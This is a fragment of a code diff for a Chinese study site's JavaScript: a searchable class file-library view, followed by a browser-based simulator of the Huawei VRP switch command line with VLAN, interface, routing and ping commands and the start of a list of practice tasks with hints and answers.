+        cards[i].classList.add("hl");
+        setTimeout(function () { cards[i].classList.remove("hl"); }, 2600);
+        return;
+      }
+    }
+  }
+  window.__LD_GOTO_SET = gotoSet;
+
+  function renderWpsSum() {
+    var host = document.getElementById("wpsSum");
+    if (!host || !DATA.wps) return;
+    var s = DATA.wps.stats || {};
+    host.innerHTML =
+      '<div class="wps-kpi"><span>目录</span><b>' + (s.dirs || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>文件</span><b>' + (s.files || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>文档</span><b>' + ((s.byExt || {})["文档"] || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>表格</span><b>' + ((s.byExt || {})["表格"] || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>PDF</span><b>' + ((s.byExt || {})["PDF"] || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>压缩包</span><b>' + ((s.byExt || {})["压缩包"] || 0) + "</b></div>" +
+      '<div class="wps-kpi"><span>最深</span><b>' + (s.depth || 0) + "</b></div>";
+  }
+
+  function renderWps() {
+    var list = document.getElementById("wpsList");
+    if (!list) return;
+    var hits = wpsFilter();
+    var kws = WPS_ST.q.toLowerCase().split(/\s+/).filter(Boolean);
+    var show = hits.slice(0, WPS_ST.show);
+    if (!hits.length) {
+      list.innerHTML = '<div class="rnone">没有匹配的条目。换个词，或点“全部”。</div>';
+    } else {
+      list.innerHTML = show.map(function (it) {
+        var k = wpsKind(it);
+        var ico = it.t === "dir" ? "DIR" : (WPS_ICO[k] || "FILE");
+        var path = it.p || "班级云库";
+        var doc = WPS_DOC[it.id];
+        return '<div class="wps-row">' +
+          '<div class="wps-ico' + (it.t === "dir" ? " dir" : "") + '">' + escR(ico) + "</div>" +
+          '<div class="wps-main"><div class="wps-name">' + hl(it.n, kws) +
+          (doc && doc.ok ? '<span class="wps-read">可读 ' + (doc.chars >= 1000 ? Math.round(doc.chars / 1000) + "k" : doc.chars) + " 字</span>" : "") + "</div>" +
+          '<div class="wps-path">' + escR(path) + " · " + escR(k) + (it.d ? " · L" + it.d : "") + (it.topic ? ' · <b class="wps-topic">' + escR(it.topic) + "</b>" : "") + "</div></div>" +
+          (doc && doc.ok ? '<button class="wps-act doc" data-doc="' + escR(it.id) + '">读全文</button>' : "") +
+          (it.u ? '<a class="wps-act" href="' + escR(it.u) + '" target="_blank" rel="noopener noreferrer">去云库 ↗</a>' : "") +
+          "</div>";
+      }).join("");
+    }
+    var cnt = document.getElementById("wpsCount");
+    if (cnt) cnt.textContent = "命中 " + hits.length + " / " + WPS.length + " 条" +
+      (hits.length > show.length ? "，已显示 " + show.length + " 条" : "");
+    var more = document.getElementById("wpsMore");
+    if (more) {
+      more.hidden = hits.length <= WPS_ST.show;
+      more.textContent = "再看 30 条（还剩 " + Math.max(0, hits.length - WPS_ST.show) + "）";
+    }
+  }
+
+  (function initWps() {
+    var host = document.getElementById("wpsList");
+    if (!host) return;
+    renderWps2();
+    renderCover();
+    renderWpsSum();
+    renderWps();
+    if (DATA.wps && DATA.wps.stats) {
+      var nEl = document.getElementById("wpsN");
+      if (nEl) nEl.textContent = DATA.wps.stats.total;
+      var bEl = document.getElementById("wpsBrief");
+      if (bEl) bEl.textContent = "目录 " + DATA.wps.stats.dirs + " · 文件 " + DATA.wps.stats.files;
+    }
+    var root = document.getElementById("wpsRoot");
+    if (root && DATA.wps && DATA.wps.root) root.href = DATA.wps.root;
+    var tops = document.getElementById("wpsTopics");
+    if (tops && DATA.wps && DATA.wps.stats && DATA.wps.stats.topics) {
+      var tp = DATA.wps.stats.topics;
+      var th = '<button class="on" data-topic="all">不分主题</button>';
+      Object.keys(tp).forEach(function (k) {
+        th += '<button data-topic="' + escR(k) + '">' + escR(k) + ' <span class="nnum">' + tp[k] + "</span></button>";
+      });
+      tops.innerHTML = th;
+      tops.addEventListener("click", function (e) {
+        var b = e.target.closest("button");
+        if (!b) return;
+        tops.querySelectorAll("button").forEach(function (x) { x.classList.remove("on"); });
+        b.classList.add("on");
+        WPS_ST.topic = b.getAttribute("data-topic");
+        WPS_ST.show = 30;
+        renderWps();
+      });
+    }
+    var q = document.getElementById("wpsQ");
+    if (q) {
+      var bar = document.createElement("div");
+      bar.className = "wps-mode";
+      bar.innerHTML = '<button data-mode="name" class="on">搜文件名</button>' +
+        '<button data-mode="body">搜正文（' + Object.keys(WPS_DOC).length + ' 份，已抽成本地文本）</button>';
+      q.parentNode.insertBefore(bar, q.nextSibling);
+      bar.addEventListener("click", function (e) {
+        var b = e.target.closest("button");
+        if (!b) return;
+        bar.querySelectorAll("button").forEach(function (x) { x.classList.remove("on"); });
+        b.classList.add("on");
+        WPS_ST.mode = b.getAttribute("data-mode");
+        if (WPS_ST.mode === "body") {
+          ensureAll(function () {
+            if (WPS_ST.q.length >= 2) renderBodyHits(WPS_ST.q);
+            else {
+              var list = document.getElementById("wpsList");
+              if (list) list.innerHTML = '<div class="rnone">输入两个字以上，在 ' + Object.keys(WPS_DOC).length + " 份正文里搜。</div>";
+            }
+          });
+        } else renderWps();
+      });
+      q.addEventListener("input", function () {
+        WPS_ST.q = q.value.trim();
+        WPS_ST.show = 30;
+        if (WPS_ST.mode === "body") {
+          if (WPS_ST.q.length >= 2) ensureAll(function () { renderBodyHits(WPS_ST.q); });
+          else renderWps();
+        } else renderWps();
+      });
+    }
+    var wl = document.getElementById("wpsList");
+    if (wl) wl.addEventListener("click", function (e) {
+      var b = e.target.closest("[data-doc]");
+      if (!b) return;
+      e.preventDefault();
+      openDoc(b.getAttribute("data-doc"), b.getAttribute("data-q") || "");
+    });
+    var chips = document.getElementById("wpsChips");
+    if (chips) chips.addEventListener("click", function (e) {
+      var b = e.target.closest("button");
+      if (!b) return;
+      chips.querySelectorAll("button").forEach(function (x) { x.classList.remove("on"); });
+      b.classList.add("on");
+      WPS_ST.kind = b.getAttribute("data-k");
+      WPS_ST.show = 30;
+      renderWps();
+    });
+    var more = document.getElementById("wpsMore");
+    if (more) more.addEventListener("click", function () {
+      WPS_ST.show += 30;
+      renderWps();
+    });
+    /* 站点固定地址：一条可复制的入口，另把 ?doc= / ?set= 还原回来 */
+    var ldu = document.getElementById("ldUrl");
+    if (ldu) {
+      var fixed = LD_URL.path() + "#wps";
+      var alt = fixed.replace("/lingdu/", "/tiku-hub/");
+      ldu.innerHTML = '<b>题库地址（两条都行）</b>' +
+        '<a href="' + escR(fixed) + '">' + escR(fixed.replace(/^https?:\/\//, "")) + "</a>" +
+        '<button data-cp="' + escR(fixed) + '">复制</button>' +
+        (alt !== fixed ? '<span class="ldurl-alt">旧名</span><a href="' + escR(alt) + '">' +
+          escR(alt.replace(/^https?:\/\//, "")) + "</a>" +
+          '<button data-cp="' + escR(alt) + '">复制</button>' : "") +
+        '<span class="ldurl-n">两条都固定生效：旧名 /tiku-hub/ 自动转到 /lingdu/，参数与锚点都带着。地址栏会随阅读位置变（?doc= 某份、?set= 某套），存下来下次回到原处。</span>';
+      ldu.addEventListener("click", function (e) {
+        var b = e.target.closest("[data-cp]");
+        if (!b) return;
+        e.preventDefault();
+        LD_URL.copy(b.getAttribute("data-cp"), b);
+      });
+    }
+    var P;
+    try { P = new URLSearchParams(location.search); } catch (e) { P = { get: function () { return null; } }; }
+    if (P.get("doc")) setTimeout(function () { openDoc(P.get("doc"), P.get("q") || ""); }, 260);
+    else if (P.get("set")) setTimeout(function () { gotoSet(P.get("set")); }, 420);
+  })();
+
+  /* 平台层 + 虚练台（代码在 site/platform.js，构建时拼在前面） */
+  try {
+    if (window.__BOOT_PLATFORM) window.__BOOT_PLATFORM({ DATA: DATA, esc: esc });
+  } catch (e) {
+    if (window.console && console.warn) console.warn("platform boot failed", e);
+  }
+
+})();
+
+﻿/* ==========================================================================
+   灵度工坊 · VRP 命令行模拟器 v0.1
+   照 eNSP / VRP 的视图与命令行为实现：用户视图 <Huawei> → 系统视图 [Huawei]
+   → 接口视图 [Huawei-GigabitEthernet0/0/1]。判分看设备状态，不看命令文本。
+   ========================================================================== */
+(function () {
+  var escF = function (s) {
+    return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+  };
+
+  var KEY = "ld.vrp.v1";
+  var TERM_MAX = 400;
+
+  /* ---------------- 设备模型 ---------------- */
+  function blankDev() {
+    return {
+      sysname: "Huawei",
+      saved: false,
+      view: "user",
+      ctx: null,
+      vlans: { "1": { name: "default" } },
+      ifs: {
+        "GigabitEthernet0/0/1": { kind: "eth", link: "access", pvid: 1, allow: [1], shut: false, desc: "", ip: null, mask: 0 },
+        "GigabitEthernet0/0/2": { kind: "eth", link: "access", pvid: 1, allow: [1], shut: false, desc: "", ip: null, mask: 0 },
+        "GigabitEthernet0/0/3": { kind: "eth", link: "access", pvid: 1, allow: [1], shut: false, desc: "", ip: null, mask: 0 },
+        "GigabitEthernet0/0/4": { kind: "eth", link: "access", pvid: 1, allow: [1], shut: false, desc: "", ip: null, mask: 0 },
+        "Vlanif1": { kind: "vlanif", vlan: 1, ip: null, mask: 0, shut: false, desc: "" }
+      },
+      routes: [],
+      hist: []
+    };
+  }
+
+  var D = blankDev();
+  var done = {};
+  var cur = 0;
+
+  function loadState() {
+    try {
+      var j = JSON.parse(localStorage.getItem(KEY) || "{}");
+      if (j.done) done = j.done;
+      if (j.dev && j.dev.ifs) {
+        D = j.dev;
+        D.hist = D.hist || [];
+        D.view = "user";
+        D.ctx = null;
+      }
+    } catch (e) {}
+  }
+  function saveState() {
+    try {
+      localStorage.setItem(KEY, JSON.stringify({ done: done, dev: { sysname: D.sysname, saved: D.saved, vlans: D.vlans, ifs: D.ifs, routes: D.routes } }));
+    } catch (e) {}
+  }
+
+  /* ---------------- 工具 ---------------- */
+  function kw(tok, word) {
+    tok = String(tok == null ? "" : tok).toLowerCase();
+    word = String(word).toLowerCase();
+    return tok.length > 0 && word.indexOf(tok) === 0;
+  }
+  function ip2n(s) {
+    var p = String(s).split(".");
+    if (p.length !== 4) return null;
+    var n = 0;
+    for (var i = 0; i < 4; i++) {
+      var v = parseInt(p[i], 10);
+      if (!(v >= 0 && v <= 255)) return null;
+      n = n * 256 + v;
+    }
+    return n;
+  }
+  function n2ip(n) {
+    return [(n >>> 24) & 255, (n >>> 16) & 255, (n >>> 8) & 255, n & 255].join(".");
+  }
+  function maskToPrefix(m) {
+    var n = ip2n(m);
+    if (n === null) return null;
+    var p = 0, seen0 = false;
+    for (var i = 31; i >= 0; i--) {
+      var b = (n >>> i) & 1;
+      if (b === 1) { if (seen0) return null; p++; } else seen0 = true;
+    }
+    return p;
+  }
+  function prefixToMask(p) {
+    if (p === 0) return "0.0.0.0";
+    return n2ip((0xffffffff << (32 - p)) >>> 0);
+  }
+  function sameNet(a, b, p) {
+    var na = ip2n(a), nb = ip2n(b);
+    if (na === null || nb === null) return false;
+    var m = p === 0 ? 0 : (0xffffffff << (32 - p)) >>> 0;
+    return ((na & m) >>> 0) === ((nb & m) >>> 0);
+  }
+  function ifaceShort(n) {
+    return n.replace("GigabitEthernet", "GE").replace("Vlanif", "Vlanif");
+  }
+  function normIface(s) {
+    var t = String(s || "").replace(/\s+/g, "");
+    var m = t.match(/^(g|ge|gi|gig|giga|gigab|gigabi|gigabit|gigabitet|gigabitethernet)0\/0\/([1-4])$/i);
+    if (m) return "GigabitEthernet0/0/" + m[2];
+    m = t.match(/^(vlanif|vlan)(\d+)$/i);
+    if (m) return "Vlanif" + parseInt(m[2], 10);
+    m = t.match(/^(lo|loop|loopback)(\d*)$/i);
+    if (m) return "LoopBack" + (m[2] || "0");
+    return null;
+  }
+
+  var VLIMIT = 4094;
+  function portCarries(ifc, vid) {
+    if (ifc.shut) return false;
+    if (ifc.link === "access") return ifc.pvid === vid;
+    if (ifc.link === "trunk") return ifc.allow.indexOf(vid) > -1;
+    if (ifc.link === "hybrid") return ifc.allow.indexOf(vid) > -1 || ifc.pvid === vid;
+    return false;
+  }
+  function vlanifUp(name) {
+    var f = D.ifs[name];
+    if (!f || f.shut || !f.ip) return false;
+    var v = f.vlan;
+    var any = false;
+    Object.keys(D.ifs).forEach(function (k) {
+      var g = D.ifs[k];
+      if (g.kind === "eth" && portCarries(g, v)) any = true;
+    });
+    return any;
+  }
+  function allIPv4() {
+    var out = [];
+    Object.keys(D.ifs).forEach(function (k) {
+      var f = D.ifs[k];
+      if (f.ip && !f.shut) out.push({ n: k, ip: f.ip, p: f.mask, v: f.kind === "vlanif" ? f.vlan : null, up: f.kind === "vlanif" ? vlanifUp(k) : true });
+    });
+    return out;
+  }
+
+  /* ---------------- 输出 ---------------- */
+  function promptStr() {
+    if (D.view === "user") return "<" + D.sysname + ">";
+    if (D.view === "system") return "[" + D.sysname + "]";
+    return "[" + D.sysname + "-" + (D.ctx === "GigabitEthernet0/0/1" || D.ctx === "GigabitEthernet0/0/2" ||
+      D.ctx === "GigabitEthernet0/0/3" || D.ctx === "GigabitEthernet0/0/4" ? D.ctx : D.ctx) + "]";
+  }
+  function errUnrec(cmd) { return "Error: Unrecognized command found at '" + cmd + "' position."; }
+  function errIncomplete(cmd) { return "Error: Incomplete command found at '" + cmd + "' position."; }
+  function errWrong(cmd) { return "Error: Wrong parameter found at '" + cmd + "' position."; }
+
+  /* ---------------- 命令实现 ---------------- */
+  function showVersion() {
+    return [
+      "Huawei Versatile Routing Platform Software",
+      "VRP (R) software, Version 5.170 (S5700 V200R019C00SPC500)",
+      "Copyright (C) 2012-2019 Huawei Technologies Co., Ltd.",
+      "HUAWEI S5700-28C-EI Routing Switch uptime is 0 day, 0 hour, 3 minutes",
+      "",
+      "S5700-28C-EI         : uptime is 0 day, 0 hour, 3 minutes",
+      "        StartupTime 2026/12/10  09:00:00",
+      "        Memory     Size : 512M  Flash  Size : 64M",
+      "",
+      "        System Name  : " + D.sysname,
+      "        System Mac   : 4C1F-CC2C-0E4D"
+    ].join("\n");
+  }
+
+  function showConfig() {
+    var L = ["#", "!Software Version V200R019C00SPC500", "sysname " + D.sysname, "#"];
+    Object.keys(D.vlans).sort(function (a, b) { return a - b; }).forEach(function (v) {
+      if (v === "1") return;
+      L.push("vlan " + v);
+      if (D.vlans[v].name && D.vlans[v].name !== "default") L.push(" name " + D.vlans[v].name);
+      L.push("#");
+    });
+    Object.keys(D.ifs).forEach(function (k) {
+      var f = D.ifs[k];
+      if (f.kind === "eth") {
+        var need = f.link !== "access" || f.pvid !== 1 || f.shut || f.desc;
+        if (!need) return;
+        L.push("interface " + k);
+        if (f.desc) L.push(" description " + f.desc);
+        if (f.link !== "access") L.push(" port link-type " + f.link);
+        if (f.link === "access" && f.pvid !== 1) L.push(" port default vlan " + f.pvid);
+        if (f.link === "trunk") {
+          L.push(" port trunk allow-pass vlan " + compressVlan(f.allow));
+        }
+        if (f.shut) L.push(" shutdown");
+        L.push("#");
+      } else if (f.kind === "vlanif") {
+        if (f.vlan === 1 && !f.ip) return;
+        L.push("interface " + k);
+        if (f.desc) L.push(" description " + f.desc);
+        if (f.ip) L.push(" ip address " + f.ip + " " + prefixToMask(f.mask));
+        if (f.shut) L.push(" shutdown");
+        L.push("#");
+      }
+    });
+    D.routes.forEach(function (r) {
+      L.push("ip route-static " + r.dst + " " + r.mask + " " + r.nh);
+      L.push("#");
+    });
+    L.push("return");
+    return L.join("\n");
+  }
+  function compressVlan(a) {
+    var v = a.slice().sort(function (x, y) { return x - y; });
+    var out = [], i = 0;
+    while (i < v.length) {
+      var j = i;
+      while (j + 1 < v.length && v[j + 1] === v[j] + 1) j++;
+      out.push(i === j ? String(v[i]) : v[i] + " to " + v[j]);
+      i = j + 1;
+    }
+    return out.join(" ");
+  }
+
+  function showVlan() {
+    var rows = ["VID  Status  Property  Ports", "---------------------------------------"];
+    Object.keys(D.vlans).sort(function (a, b) { return a - b; }).forEach(function (v) {
+      var ports = [];
+      Object.keys(D.ifs).forEach(function (k) {
+        var f = D.ifs[k];
+        if (f.kind === "eth" && portCarries(f, parseInt(v, 10))) ports.push(ifaceShort(k));
+      });
+      rows.push(padR(v, 5) + " " + "enable  default   " + (ports.length ? ports.join(", ") : "-"));
+    });
+    return rows.join("\n");
+  }
+  function padR(s, n) { s = String(s); while (s.length < n) s += " "; return s; }
+  function padL(s, n) { s = String(s); while (s.length < n) s = " " + s; return s; }
+
+  function showIfBrief() {
+    var L = ["PHY: Physical", "*down: administratively down", "#down: The status is down", "",
+      "Interface                 PHY     Protocol  InUti OutUti   inErrors  outErrors"];
+    Object.keys(D.ifs).forEach(function (k) {
+      var f = D.ifs[k];
+      var phy = f.shut ? "*down" : "up";
+      var proto = f.kind === "vlanif" ? (vlanifUp(k) ? "up" : "down") : (f.shut ? "down" : "up");
+      L.push(padR(k, 26) + padR(phy, 8) + padR(proto, 10) + "0%    0%       0         0");
+    });
+    return L.join("\n");
+  }
+
+  function showRouting() {
+    var L = ["Route Flags: R - relay, D - download to fib", "------------------------------------------------------------------------------",
+      "Routing Tables: Public", "         Destinations : " + (D.routes.length + allIPv4().length) + "       Routes : " + (D.routes.length + allIPv4().length), "",
+      "Destination/Mask    Proto   Pre  Cost      Flags NextHop         Interface", ""];
+    allIPv4().forEach(function (x) {
+      if (x.v !== null && !x.up) return;
+      var m = prefixToMask(x.p);
+      L.push(padR(x.ip.replace(/\.\d+$/, ".0") + "/" + x.p, 20) + "Direct  0    0           D   " + padR(x.ip, 16) + x.n);
+    });
+    L.push(padR("127.0.0.0/8", 20) + "Direct  0    0           D   127.0.0.1       InLoopBack0");
+    D.routes.forEach(function (r) {
+      var p = maskToPrefix(r.mask);
+      L.push(padR(r.dst + "/" + (p === null ? 32 : p), 20) + "Static  60   0           RD  " + padR(r.nh, 16) + r.iface);
+    });
+    return L.join("\n");
+  }
+
+  function showThis() {
+    if (D.view !== "iface") return showConfig();
+    var f = D.ifs[D.ctx];
+    if (!f) return "#";
+    var L = ["interface " + D.ctx];
+    if (f.desc) L.push(" description " + f.desc);
+    if (f.kind === "eth") {
+      L.push(" port link-type " + f.link);
+      if (f.link === "access") L.push(" port default vlan " + f.pvid);
+      else L.push(" port trunk allow-pass vlan " + compressVlan(f.allow));
+      if (f.shut) L.push(" shutdown");
+    } else if (f.ip) {
+      L.push(" ip address " + f.ip + " " + prefixToMask(f.mask));
+    }
+    L.push("return");
+    return L.join("\n");
+  }
+
+  function ping(host) {
+    if (ip2n(host) === null) return "Error: Wrong parameter found at '" + host + "' position.";
+    var up = allIPv4().filter(function (x) { return x.v === null || x.up; });
+    var ok = false, ttl = 255;
+    up.forEach(function (x) {
+      if (sameNet(x.ip, host, x.p)) { ok = true; ttl = 255; }
+    });
+    if (!ok) {
+      D.routes.forEach(function (r) {
+        var p = maskToPrefix(r.mask);
+        if (p !== null && sameNet(r.dst, host === r.dst ? host : r.dst, 32) && sameNet(host, r.dst, p)) { ok = true; ttl = 254; }
+      });
+    }
+    var L = ["  PING " + host + ": 56  data bytes, press CTRL_C to break"];
+    for (var i = 1; i <= 5; i++) {
+      L.push(ok ? "    Reply from " + host + ": bytes=56 Sequence=" + i + " ttl=" + ttl + " time=" + (i + 1) + " ms"
+        : "    Request time out");
+    }
+    L.push("");
+    L.push("  --- " + host + " ping statistics ---");
+    L.push("    5 packet(s) transmitted");
+    L.push(ok ? "    5 packet(s) received" : "    0 packet(s) received");
+    L.push("    " + (ok ? "0.00%" : "100.00%") + " packet loss");
+    if (ok) L.push("    round-trip min/avg/max = " + 1 + "/" + 4 + "/" + 6 + " ms");
+    return L.join("\n");
+  }
+
+  /* ---------------- 命令处理 ---------------- */
+  var OUT = "", ERR = "", VIEW_CHANGED = false;
+
+  function out(s) { OUT += (OUT ? "\n" : "") + s; }
+  function bad(s) { ERR += (ERR ? "\n" : "") + s; }
+
+  function enterView(v, ctx) {
+    D.view = v; D.ctx = ctx || null; VIEW_CHANGED = true;
+  }
+
+  function handle(tokens) {
+    OUT = ""; ERR = ""; VIEW_CHANGED = false;
+    var t = tokens[0] || "";
+    var p = tokens[1] || "";
+    var p2 = tokens[2] || "";
+
+    /* ---- 全视图通用 ---- */
+    if (kw(t, "quit")) {
+      if (D.view === "iface") enterView("system");
+      else if (D.view === "system") enterView("user");
+      return;
+    }
+    if (kw(t, "return")) { if (D.view !== "user") enterView("user"); return; }
+    if (kw(t, "display")) return doDisplay(tokens.slice(1));
+    if (kw(t, "save")) {
+      out("The current configuration will be written to the device.");
+      out("Are you sure to continue?[Y/N]:");
+      D.pendingSave = true;
+      return;
+    }
+    if (kw(t, "ping")) { out(ping(p)); return; }
+
+    /* ---- 用户视图 ---- */
+    if (D.view === "user") {
+      if (kw(t, "system-view")) { enterView("system"); return; }
+      if (kw(t, "reset")) { out("Warning: All configuration will be reset to the default. Continue? [Y/N]:"); D.pendingReset = true; return; }
+      bad(errUnrec(t));
+      return;
+    }
+
+    /* ---- 系统视图 ---- */
+    if (D.view === "system") {
+      if (kw(t, "sysname")) {
+        if (!p) { bad(errIncomplete(t)); return; }
+        D.sysname = tokens.slice(1).join(" ");
+        return;
+      }
+      if (kw(t, "vlan")) {
+        if (kw(p, "batch")) {
+          var ids = [];
+          tokens.slice(2).forEach(function (x) {
+            var mm = String(x).match(/^(\d+)(?:to(\d+))?$/i);
+            if (!mm) return;
+            var a = parseInt(mm[1], 10), b = mm[2] ? parseInt(mm[2], 10) : a;
+            for (var i = a; i <= b && i <= VLIMIT; i++) ids.push(i);
+          });
+          if (!ids.length) { bad(errIncomplete(t)); return; }
+          ids.forEach(function (i) { D.vlans[String(i)] = D.vlans[String(i)] || { name: "VLAN" + pad3(i) }; });
+          out("Info: This operation may take a few seconds. Please wait for a moment...done.");
+          return;
+        }
+        var vv = parseInt(p, 10);
+        if (!(vv >= 1 && vv <= VLIMIT)) { bad(errWrong(p || t)); return; }
+        D.vlans[String(vv)] = D.vlans[String(vv)] || { name: "VLAN" + pad3(vv) };
+        if (kw(p2, "name") && tokens[3]) D.vlans[String(vv)].name = tokens[3];
+        return;
+      }
+      if (kw(t, "interface")) {
+        var nm = normIface(p2 ? p + p2 : p);
+        if (!nm) { bad(errWrong(p || t)); return; }
+        if (!D.ifs[nm]) {
+          if (/^Vlanif/.test(nm)) {
+            var vid = parseInt(nm.replace("Vlanif", ""), 10);
+            D.ifs[nm] = { kind: "vlanif", vlan: vid, ip: null, mask: 0, shut: false, desc: "" };
+          } else if (/^LoopBack/.test(nm)) {
+            D.ifs[nm] = { kind: "loop", ip: null, mask: 0, shut: false, desc: "" };
+          } else { bad(errWrong(p || t)); return; }
+        }
+        enterView("iface", nm);
+        return;
+      }
+      if (kw(t, "ip") && kw(p, "route-static")) {
+        var dst = tokens[2], mask = tokens[3], nh = tokens[4];
+        if (ip2n(dst) === null) { bad(errWrong(dst || p)); return; }
+        var pk = maskToPrefix(mask);
+        if (pk === null && /^\d+$/.test(mask || "")) { pk = parseInt(mask, 10); mask = prefixToMask(pk); }
+        if (pk === null) { bad(errWrong(mask || p)); return; }
+        if (ip2n(nh) === null) { bad(errWrong(nh || p)); return; }
+        var ifn = "NULL0";
+        allIPv4().forEach(function (x) { if (!ifn || ifn === "NULL0") { if (sameNet(x.ip, nh, x.p)) ifn = x.n; } });
+        var dup = false;
+        D.routes.forEach(function (r) { if (r.dst === dst && r.mask === mask) { r.nh = nh; r.iface = ifn; dup = true; } });
+        if (!dup) D.routes.push({ dst: dst, mask: mask, nh: nh, iface: ifn });
+        return;
+      }
+      if (kw(t, "undo")) return doUndo(tokens.slice(1), "system");
+      bad(errUnrec(t));
+      return;
+    }
+
+    /* ---- 接口视图 ---- */
+    if (D.view === "iface") {
+      var f = D.ifs[D.ctx];
+      if (!f) { enterView("system"); bad(errWrong(t)); return; }
+      if (kw(t, "description")) { f.desc = tokens.slice(1).join(" "); return; }
+      if (kw(t, "shutdown")) { f.shut = true; return; }
+      if (kw(t, "ip") && kw(p, "address")) {
+        if (ip2n(p2) === null) { bad(errWrong(p2 || p)); return; }
+        var pm = maskToPrefix(tokens[3] || "");
+        if (pm === null && /^\d+$/.test(tokens[3] || "")) pm = parseInt(tokens[3], 10);
+        if (pm === null) { bad(errWrong(tokens[3] || p)); return; }
+        f.ip = p2; f.mask = pm; return;
+      }
+      if (kw(t, "port")) return doPort(f, tokens.slice(1));
+      if (kw(t, "undo")) return doUndo(tokens.slice(1), "iface", f);
+      bad(errUnrec(t));
+      return;
+    }
+  }
+
+  function pad3(n) { n = String(n); while (n.length < 3) n = "0" + n; return n; }
+
+  function doPort(f, tk) {
+    var a = tk[0] || "", b = tk[1] || "", c = tk[2] || "", d = tk[3] || "";
+    if (kw(a, "link-type")) {
+      if (kw(b, "access")) { f.link = "access"; f.pvid = f.pvid || 1; f.allow = [f.pvid]; return; }
+      if (kw(b, "trunk")) { f.link = "trunk"; f.allow = f.allow.length ? f.allow : [1]; f.pvid = f.pvid || 1; return; }
+      if (kw(b, "hybrid")) { f.link = "hybrid"; return; }
+      bad(errWrong(b || a)); return;
+    }
+    if (kw(a, "default") && kw(b, "vlan")) {
+      var v = parseInt(c, 10);
+      if (!(v >= 1 && v <= VLIMIT)) { bad(errWrong(c || b)); return; }
+      if (!D.vlans[String(v)]) { bad("Error: The VLAN does not exist."); return; }
+      if (f.link !== "access") { bad("Error: Please renew the default configurations."); return; }
+      f.pvid = v; f.allow = [v]; return;
+    }
+    if (kw(a, "trunk")) {
+      if (kw(b, "allow-pass") && kw(c, "vlan")) {
+        if (f.link !== "trunk") { bad("Error: Please renew the default configurations."); return; }
+        if (kw(d, "all")) { f.allow = []; for (var i = 1; i <= VLIMIT; i++) f.allow.push(i); return; }
+        var list = [];
+        tk.slice(3).forEach(function (x) {
+          var mm = String(x).match(/^(\d+)(?:to(\d+))?$/i);
+          if (!mm) return;
+          var s = parseInt(mm[1], 10), e = mm[2] ? parseInt(mm[2], 10) : s;
+          for (var k = s; k <= e && k <= VLIMIT; k++) if (f.allow.indexOf(k) < 0) list.push(k);
+        });
+        if (!list.length) { bad(errIncomplete("vlan")); return; }
+        f.allow = f.allow.concat(list); return;
+      }
+      if (kw(b, "pvid") && kw(c, "vlan")) {
+        var pv = parseInt(d, 10);
+        if (!D.vlans[String(pv)]) { bad("Error: The VLAN does not exist."); return; }
+        f.pvid = pv; return;
+      }
+    }
+    bad(errUnrec(a || "port"));
+  }
+
+  function doUndo(tk, scope, f) {
+    var a = tk[0] || "", b = tk[1] || "", c = tk[2] || "", d = tk[3] || "";
+    if (scope === "iface") {
+      if (kw(a, "shutdown")) { f.shut = false; return; }
+      if (kw(a, "description")) { f.desc = ""; return; }
+      if (kw(a, "ip") && kw(b, "address")) { f.ip = null; f.mask = 0; return; }
+      if (kw(a, "port")) {
+        var x = tk[1] || "", y = tk[2] || "", z = tk[3] || "";
+        if (kw(x, "default")) { f.pvid = 1; f.allow = [1]; return; }
+        if (kw(x, "trunk") && kw(y, "allow-pass")) {
+          if (kw(z, "all")) { f.allow = [1]; return; }
+          var rm = [];
+          tk.slice(3).forEach(function (q) {
+            var mm = String(q).match(/^(\d+)(?:to(\d+))?$/i);
+            if (!mm) return;
+            var s = parseInt(mm[1], 10), e = mm[2] ? parseInt(mm[2], 10) : s;
+            for (var k = s; k <= e; k++) rm.push(k);
+          });
+          f.allow = f.allow.filter(function (v) { return rm.indexOf(v) < 0; });
+          return;
+        }
+        if (kw(x, "link-type")) { f.link = "access"; f.pvid = 1; f.allow = [1]; return; }
+      }
+    }
+    if (scope === "system") {
+      if (kw(a, "vlan")) {
+        var v = parseInt(b, 10);
+        if (v === 1) { bad("Error: The VLAN 1 cannot be deleted."); return; }
+        if (!D.vlans[String(v)]) { bad("Error: The VLAN does not exist."); return; }
+        delete D.vlans[String(v)];
+        Object.keys(D.ifs).forEach(function (k) {
+          var g = D.ifs[k];
+          if (g.kind === "eth" && g.pvid === v) { g.pvid = 1; g.allow = [1]; }
+          if (g.kind === "eth" && g.link === "trunk") g.allow = g.allow.filter(function (x) { return x !== v; });
+          if (g.kind === "vlanif" && g.vlan === v) delete D.ifs[k];
+        });
+        return;
+      }
+      if (kw(a, "interface")) {
+        var nm = normIface(c ? b + c : b);
+        if (nm && D.ifs[nm] && /^Vlanif/.test(nm)) { delete D.ifs[nm]; return; }
+        bad(errWrong(b || a)); return;
+      }
+      if (kw(a, "ip") && kw(b, "route-static")) {
+        var dst = tk[2], mask = tk[3], nh = tk[4];
+        var keep = D.routes.filter(function (r) { return !(r.dst === dst && (mask ? r.mask === mask : true) && (nh ? r.nh === nh : true)); });
+        D.routes = keep;
+        return;
+      }
+    }
+    bad(errUnrec(a || "undo"));
+  }
+
+  function doDisplay(tk) {
+    var a = tk[0] || "", b = tk[1] || "";
+    if (kw(a, "version")) { out(showVersion()); return; }
+    if (kw(a, "current-configuration") || (kw(a, "current") && kw(b, "configuration"))) { out(showConfig()); return; }
+    if (kw(a, "this")) { out(showThis()); return; }
+    if (kw(a, "vlan")) { out(showVlan()); return; }
+    if (kw(a, "ip")) {
+      if (kw(b, "routing-table")) { out(showRouting()); return; }
+      if (kw(b, "interface")) { out(showIfBrief()); return; }
+      out(errUnrec("ip " + b)); return;
+    }
+    if (kw(a, "interface")) { out(showIfBrief()); return; }
+    if (kw(a, "history")) { out((D.hist || []).map(function (h, i) { return padL(i + 1, 4) + "  " + h; }).join("\n") || ""); return; }
+    bad(errUnrec(a || "display"));
+  }
+
+  /* ---------------- 8 关任务 ---------------- */
+  var TASKS = [
+    {
+      id: "t1", t: "改名 + 保存",
+      brief: "把设备名从 <code>Huawei</code> 改成 <code>SW1</code>，再保存配置（<code>save</code> 后回 <code>y</code>）。",
+      hint: "system-view 进系统视图，sysname SW1 改名，quit 回用户视图后 save。",
+      answer: "system-view\nsysname SW1\nquit\nsave\ny",
